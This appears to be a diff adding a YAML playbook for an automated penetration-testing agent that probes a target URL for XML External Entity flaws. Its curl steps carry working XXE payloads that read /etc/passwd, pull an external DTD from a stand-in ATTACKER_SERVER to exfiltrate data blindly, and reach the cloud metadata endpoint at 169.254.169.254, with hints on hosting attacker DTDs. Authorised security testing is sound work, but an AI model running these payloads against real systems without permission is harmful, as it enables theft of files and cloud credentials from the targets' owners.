@@ -1,0 +1,59 @@
+name: xxe_detection
+version: "1.0"
+description: "Detect XML External Entity (XXE) injection vulnerabilities"
+author: SABER Team
+tags: [web, xxe, xml, injection, owasp-top10]
+keywords: [xxe, xml external entity, xml injection, dtd, entity expansion, oob xxe]
+phase: EXPLOIT
+modes: [PENTEST, BUG_BOUNTY]
+
+inputs:
+  - name: target
+    description: Target URL.
+    required: true
+
+tools:
+  - httpx
+  - curl
+
+steps:
+  - id: step_1
+    description: "Identify XML-accepting endpoints by probing content-type handling"
+    tool: httpx
+    action: exec
+    args: "-u {{target}} -H 'Content-Type: application/xml' -H 'Accept: application/xml' -status-code -content-type -o /workspace/output/httpx_xxe_recon.txt"
+    timeout: 60
+
+  - id: step_2
+    description: "Send classic XXE payload to read local files via entity expansion"
+    tool: curl
+    action: exec
+    args: "-X POST {{target}} -H 'Content-Type: application/xml' -d '<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><root>&xxe;</root>' -o /workspace/output/xxe_classic.txt -D /workspace/output/xxe_classic_headers.txt -s"
+    timeout: 90
+
+  - id: step_3
+    description: "Test out-of-band (OOB) XXE via external DTD to exfiltrate data blindly"
+    tool: curl
+    action: exec
+    args: "-X POST {{target}} -H 'Content-Type: application/xml' -d '<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM \"http://ATTACKER_SERVER/xxe.dtd\">%xxe;]><root>test</root>' -o /workspace/output/xxe_oob.txt -D /workspace/output/xxe_oob_headers.txt -s"
+    timeout: 120
+
+  - id: step_4
+    description: "Test parameter entity and SSRF via XXE against internal services"
+    tool: curl
+    action: exec
+    args: "-X POST {{target}} -H 'Content-Type: application/xml' -d '<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/\">]><root>&xxe;</root>' -o /workspace/output/xxe_ssrf.txt -s"
+    timeout: 90
+
+thinking_hints:
+  - "Check if the endpoint accepts XML by changing Content-Type to application/xml or text/xml."
+  - "For blind XXE, use out-of-band techniques with an external DTD hosted on an attacker server."
+  - "Try different entity types: SYSTEM for file read, PUBLIC for alternative parsers, parameter entities for blind."
+
+fp_rules:
+  - pattern: "XML parsing error"
+    action: verify
+  - pattern: "entity not allowed"
+    action: mark_as_not_vulnerable
+  - pattern: "empty response body"
+    action: retry_with_oob_technique
